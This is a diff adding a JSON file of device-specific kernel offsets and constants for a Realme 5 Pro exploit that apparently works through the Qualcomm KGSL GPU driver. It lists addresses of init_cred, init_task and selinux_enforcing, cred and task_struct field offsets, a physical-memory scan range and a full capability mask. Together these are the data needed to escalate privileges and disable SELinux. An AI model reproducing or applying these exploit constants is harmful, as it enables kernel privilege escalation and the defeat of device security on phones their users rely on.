@@ -1,0 +1,51 @@
+{
+  "device": "Realme 5 Pro",
+  "models": ["RMX1971", "RMX1971EX"],
+  "supported_builds": [
+    {
+      "android": "9",
+      "display_id": "RMX1971EX_11_A.20",
+      "ota": "RMX1971EX_11.A.20_2010_202007162042",
+      "build_fingerprint": "realme/RMX1971/RMX1971:9/PKQ1.190101.001/1578294945:user/release-keys",
+      "kernel_release": "4.9.112-perf+",
+      "page_size": 4096,
+      "va_bits": 39,
+      "ram_pages": 4
+    }
+  ],
+  "kernel_offsets_from_image_base": {
+    "linux_banner": "0x1180078",
+    "memstart_addr": "0x180e060",
+    "selinux_enforcing": "0x1ff4000",
+    "init_task": "0x1d9b800",
+    "init_cred": "0x1da9c28"
+  },
+  "struct_offsets": {
+    "task_struct.tasks": "0x4f0",
+    "task_struct.pid": "0x5f0",
+    "task_struct.real_cred": "0x7a8",
+    "task_struct.cred": "0x7b0",
+    "cred.usage": "0x0",
+    "cred.uid": "0x4",
+    "cred.gid": "0x8",
+    "cred.euid": "0x14",
+    "cred.egid": "0x18",
+    "cred.securebits": "0x24",
+    "cred.cap_inheritable": "0x28",
+    "cred.cap_permitted": "0x30",
+    "cred.cap_effective": "0x38",
+    "cred.cap_bset": "0x40",
+    "cred.cap_ambient": "0x48"
+  },
+  "exploit_constants": {
+    "page_offset": "0xffffffc000000000",
+    "memstart_observed_range": "signed linear-map KASLR offset",
+    "arm64_image_magic": "0x644d5241",
+    "image_header_magic_offset": "0x38",
+    "kernel_phys_scan_start": "0x80000000",
+    "kernel_phys_scan_end": "0x86000000",
+    "kernel_phys_scan_step": "0x10000",
+    "cap_full_set": "0x3fffffffff"
+  },
+  "notes": "Offsets are specific to RMX1971 A.20 (kernel 4.9.112-perf+, 4 KiB pages, 39-bit VA). The exploit checks the model, kernel release and build display before touching KGSL. No firmware or proprietary blobs are included in this repository."
+}
